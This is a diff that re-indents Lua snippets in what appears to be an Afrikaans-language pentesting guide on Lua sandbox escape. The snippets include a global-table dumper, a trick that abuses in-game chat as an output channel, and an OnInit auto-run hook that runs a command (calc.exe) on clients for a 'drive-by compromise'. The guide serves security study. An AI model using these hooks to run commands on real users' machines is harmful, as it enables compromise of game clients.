@@ -16,27 +16,27 @@ Kernidees:
 ```lua
 -- Minimal _G dumper for any Lua sandbox with some output primitive `out`
 local function dump_globals(out)
-out("=== DUMPING _G ===")
-for k, v in pairs(_G) do
-out(tostring(k) .. " = " .. tostring(v))
-end
+  out("=== DUMPING _G ===")
+  for k, v in pairs(_G) do
+    out(tostring(k) .. " = " .. tostring(v))
+  end
 end
 ```
 - Indien geen print() beskikbaar is nie, hergebruik in-VM-kanale. Voorbeeld uit ’n MMO-behuisingskrip-VM waar kletsuitvoer slegs ná ’n klankoproep werk; die volgende bou ’n betroubare uitvoerfunksie:<sup>[[1]](#references)</sup>
 ```lua
 -- Build an output channel using in-game primitives
 local function ButlerOut(label)
--- Some engines require enabling an audio channel before speaking
-H.PlaySound(0, "r[1]") -- quirk: required before H.Say()
-return function(msg)
-H.Say(label or 1, msg)
-end
+  -- Some engines require enabling an audio channel before speaking
+  H.PlaySound(0, "r[1]") -- quirk: required before H.Say()
+  return function(msg)
+    H.Say(label or 1, msg)
+  end
 end
 
 function OnMenu(menuNum)
-if menuNum ~= 3 then return end
-local out = ButlerOut(1)
-dump_globals(out)
+  if menuNum ~= 3 then return end
+  local out = ButlerOut(1)
+  dump_globals(out)
 end
 ```
 Veralgemeen hierdie patroon vir jou teiken: enige tekskassie, toast, logger of UI-callback wat stringe aanvaar, kan as stdout vir verkenning optree.
@@ -62,7 +62,7 @@ Notas:
 As die host-toepassing scripts na clients stoot en die VM auto-run hooks (bv. OnInit/OnLoad/OnEnter) blootstel, plaas jou payload daar vir ’n drive-by compromise sodra die script laai:<sup>[[1]](#references)</sup>
 ```lua
 function OnInit()
-io.popen("calc.exe") -- or any command
+  io.popen("calc.exe") -- or any command
 end
 ```
 Enige ekwivalente callback (OnLoad, OnEnter, ens.) veralgemeen hierdie tegniek wanneer scripts outomaties op die client versend en uitgevoer word.
